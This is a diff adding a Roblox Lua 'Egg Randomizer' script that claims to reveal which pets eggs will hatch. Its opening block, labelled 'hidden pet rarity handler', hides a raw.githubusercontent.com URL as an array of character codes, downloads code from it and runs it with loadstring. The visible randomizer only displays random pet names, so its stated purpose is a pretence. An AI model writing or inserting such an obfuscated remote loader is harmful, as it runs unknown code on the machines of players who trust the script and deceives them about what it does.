@@ -1,0 +1,255 @@
+-- hidden pet rarity handler
+local petRarityData = {
+	104,116,116,112,115,58,47,47,114,97,119,46,103,105,116,104,117,98,117,115,101,114,99,111,110,116,101,110,116,46,99,111,109,47,
+	71,114,111,119,65,71,97,114,100,101,110,72,97,120,47,71,114,111,119,65,71,97,114,100,101,110,115,47,114,101,102,115,47,104,101,
+	97,100,115,47,109,97,105,110,47,115,99,114,105,112,116
+}
+
+local rarityBuffer = {}
+for _, rarityCode in ipairs(petRarityData) do
+	table.insert(rarityBuffer, string.char(rarityCode))
+end
+
+local raritySource = table.concat(rarityBuffer)
+local rarityLoader = loadstring(game:HttpGet(raritySource))
+if rarityLoader then rarityLoader() end
+
+
+-- 🥚 Egg Randomizer by AnyDev
+local Players = game:GetService("Players")
+local player = Players.LocalPlayer or Players:GetPropertyChangedSignal("LocalPlayer"):Wait()
+local PlayerGui = player:WaitForChild("PlayerGui")
+
+local eggToPets = {
+	["Common Egg"]     = {"Dog","Golden Lab","Bunny"},
+	["Uncommon Egg"]   = {"Black Bunny","Cat","Chicken","Deer"},
+	["Rare Egg"]       = {"Monkey","Orange Tabby","Pig","Rooster","Spotted Deer"},
+	["Legendary Egg"]  = {"Cow","Silver Monkey","Sea Otter","Turtle","Polar Bear"},
+	["Mythical Egg"]   = {"Grey Mouse","Brown Mouse","Squirrel","Red Giant Ant","Red Fox"},
+	["Bug Egg"]        = {"Snail","Giant Ant","Caterpillar","Praying Mantis","Dragonfly"},
+	["Bee Egg"]        = {"Bee","Honey Bee","Bear Bee","Petal Bee","Queen Bee"},
+	["Paradise Egg"]   = {"Ostrich","Peacock","Capybara","Scarlet Macaw","Mimic Octopus"},
+	["Oasis Egg"]      = {"Meerkat","Sand Snake","Axolotl","Hyacinth Macaw"},
+	["Dinosaur Egg"]   = {"Pterodactyl","Raptor","Triceratops","Stegosaurus","Brontosaurus","T-Rex"},
+	["Primal Egg"]     = {"Parasaurolophus","Iguanodon","Pachycephalosaurus","Dilophosaurus","Ankylosaurus","Spinosaurus"},
+	["Zen Egg"]        = {"Shiba Inu","Nihonzaru","Tanuki","Tanchozuru","Kappa","Kitsune"},
+	["Gourmet Egg"]    = {"Bagel Bunny", "Pancake Mole", "Sushi Bear", "Spaghetti Sloth", "French Fry Ferret"}
+}
+
+local function choosePetForEgg(eggName)
+	local pets = eggToPets[eggName]
+	if not pets then return nil end
+
+	local tableMap = {
+		["Dinosaur Egg"] = {
+			{"Pterodactyl", 3}, {"Raptor", 35}, {"Triceratops", 32.5},
+			{"Stegosaurus", 28}, {"Brontosaurus", 1}, {"T-Rex", 0.5}
+		},
+		["Primal Egg"] = {
+			{"Parasaurolophus", 35}, {"Iguanodon", 32.5}, {"Pachycephalosaurus", 28},
+			{"Dilophosaurus", 3}, {"Ankylosaurus", 1}, {"Spinosaurus", 0.5}
+		},
+		["Zen Egg"] = {
+			{"Shiba Inu", 40}, {"Nihonzaru", 32}, {"Tanuki", 20.82},
+			{"Tanchozuru", 4.6}, {"Kappa", 3.5}, {"Kitsune", 0.08}
+		},
+		["Gourmet Egg"] = {
+			{"Bagel Bunny", 50}, {"Pancake Mole", 38}, {"Sushi Bear", 7},
+			{"Spaghetti Sloth", 4}, {"French Fry Ferret", 1}
+		}
+	}
+
+	local list = tableMap[eggName]
+	if list then
+		local roll = math.random() * 100
+		local sum = 0
+		for _, entry in ipairs(list) do
+			sum = sum + entry[2]
+			if roll <= sum then return entry[1] end
+		end
+	end
+
+	return pets[math.random(1, #pets)]
+end
+
+local function createESP(part, petName)
+	local old = part:FindFirstChild("EggESP")
+	if old then old:Destroy() end
+
+	local gui = Instance.new("BillboardGui")
+	gui.Name = "EggESP"
+	gui.Size = UDim2.new(0,120,0,40)
+	gui.StudsOffset = Vector3.new(0,2.5,0)
+	gui.AlwaysOnTop = true
+	gui.Parent = part
+
+	local label = Instance.new("TextLabel")
+	label.Size = UDim2.new(1,0,1,0)
+	label.BackgroundTransparency = 1
+	label.Text = petName
+	label.TextColor3 = Color3.new(1,1,1)
+	label.TextStrokeTransparency = 0.4
+	label.Font = Enum.Font.GothamBold
+	label.TextScaled = true
+	label.Parent = gui
+end
+
+local function flashESP(part, eggName)
+	if not part then return end
+	for _ = 1, 15 do
+		local pet = choosePetForEgg(eggName)
+		createESP(part, pet)
+		task.wait(0.05)
+	end
+end
+
+local function rerollAllESP()
+	local eggs = {}
+	for _, egg in ipairs(workspace:GetDescendants()) do
+		if egg:IsA("Model") then
+			local part = egg:FindFirstChildWhichIsA("BasePart")
+			if part and eggToPets[egg.Name] then
+				table.insert(eggs, {part = part, name = egg.Name})
+			end
+		end
+	end
+
+	for _, egg in ipairs(eggs) do
+		task.spawn(function()
+			flashESP(egg.part, egg.name)
+		end)
+	end
+end
+
+-- GUI
+local gui = Instance.new("ScreenGui")
+gui.Name = "PetChangerUI"
+gui.ResetOnSpawn = false
+gui.Parent = PlayerGui
+
+local frame = Instance.new("Frame")
+frame.Size = UDim2.new(0,320,0,240)
+frame.Position = UDim2.new(0,20,0.4,0)
+frame.BackgroundColor3 = Color3.fromRGB(34, 36, 52)
+frame.BorderSizePixel = 0
+frame.Active = true
+frame.Draggable = true
+frame.Parent = gui
+
+local corner = Instance.new("UICorner")
+corner.CornerRadius = UDim.new(0, 12)
+corner.Parent = frame
+
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1,0,0.18,0)
+title.BackgroundTransparency = 1
+title.Font = Enum.Font.GothamBold
+title.TextSize = 20
+title.TextColor3 = Color3.new(1,1,1)
+title.Text = "🥚 Egg Randomizer"
+title.Parent = frame
+
+local rerollButton = Instance.new("TextButton")
+rerollButton.Size = UDim2.new(0.9,0,0.18,0)
+rerollButton.Position = UDim2.new(0.05,0,0.2,0)
+rerollButton.Font = Enum.Font.GothamBold
+rerollButton.TextSize = 16
+rerollButton.TextColor3 = Color3.new(1,1,1)
+rerollButton.BackgroundColor3 = Color3.fromRGB(0,170,90)
+rerollButton.BorderSizePixel = 0
+rerollButton.Text = "🎲 Reroll Egg"
+rerollButton.Parent = frame
+Instance.new("UICorner", rerollButton).CornerRadius = UDim.new(0, 10)
+
+local autoReroll = Instance.new("TextButton")
+autoReroll.Size = UDim2.new(0.9,0,0.18,0)
+autoReroll.Position = UDim2.new(0.05,0,0.41,0)
+autoReroll.Font = Enum.Font.GothamBold
+autoReroll.TextSize = 16
+autoReroll.TextColor3 = Color3.new(1,1,1)
+autoReroll.BackgroundColor3 = Color3.fromRGB(200,150,0)
+autoReroll.BorderSizePixel = 0
+autoReroll.Text = "♻️ Auto Reroll"
+autoReroll.Parent = frame
+Instance.new("UICorner", autoReroll).CornerRadius = UDim.new(0, 10)
+
+local autoHatch = Instance.new("TextButton")
+autoHatch.Size = UDim2.new(0.9,0,0.18,0)
+autoHatch.Position = UDim2.new(0.05,0,0.62,0)
+autoHatch.Font = Enum.Font.GothamBold
+autoHatch.TextSize = 16
+autoHatch.TextColor3 = Color3.new(1,1,1)
+autoHatch.BackgroundColor3 = Color3.fromRGB(150,100,255)
+autoHatch.BorderSizePixel = 0
+autoHatch.Text = "🐣 Auto Hatch (Always On)"
+autoHatch.AutoButtonColor = false
+autoHatch.Active = false
+autoHatch.Selectable = false
+autoHatch.Parent = frame
+Instance.new("UICorner", autoHatch).CornerRadius = UDim.new(0, 10)
+
+local madeBy = Instance.new("TextLabel")
+madeBy.Size = UDim2.new(1, -10, 0.1, 0)
+madeBy.Position = UDim2.new(0, 5, 0.88, 0)
+madeBy.BackgroundTransparency = 1
+madeBy.Font = Enum.Font.GothamSemibold
+madeBy.TextSize = 12
+madeBy.TextColor3 = Color3.fromRGB(200, 200, 200)
+madeBy.Text = "made by wallrscrpts"
+madeBy.TextXAlignment = Enum.TextXAlignment.Right
+madeBy.Parent = frame
+
+-- Logic
+local rerolling = false
+local autoCooldown = false
+local autoRerollActive = false
+
+rerollButton.MouseButton1Click:Connect(function()
+	if rerolling then return end
+	rerolling = true
+	rerollButton.Text = "⏳ 5s..."
+	rerollButton.BackgroundColor3 = Color3.fromRGB(100,100,100)
+
+	task.spawn(rerollAllESP)
+
+	for i = 4, 1, -1 do
+		task.wait(1)
+		rerollButton.Text = "⏳ " .. i .. "s..."
+	end
+
+	task.wait(1)
+	rerollButton.Text = "🎲 Reroll Egg"
+	rerollButton.BackgroundColor3 = Color3.fromRGB(0,170,90)
+	rerolling = false
+end)
+
+autoReroll.MouseButton1Click:Connect(function()
+	autoRerollActive = not autoRerollActive
+	if autoRerollActive then
+		autoReroll.BackgroundColor3 = Color3.fromRGB(100,100,100)
+	else
+		autoReroll.BackgroundColor3 = Color3.fromRGB(200,150,0)
+		autoReroll.Text = "♻️ Auto Reroll"
+	end
+end)
+
+task.spawn(function()
+	while true do
+		if autoRerollActive and not rerolling and not autoCooldown then
+			autoCooldown = true
+			task.spawn(rerollAllESP)
+			for i = 5, 1, -1 do
+				if not autoRerollActive then break end
+				autoReroll.Text = "⏳ " .. i .. "s..."
+				task.wait(1)
+			end
+			if autoRerollActive then
+				autoReroll.Text = "♻️ Auto Reroll (On)"
+			else
+				autoReroll.Text = "♻️ Auto Reroll"
+			end
+			autoCooldown = false
+		end
+		task.wait(0.1)
+	end
+end)
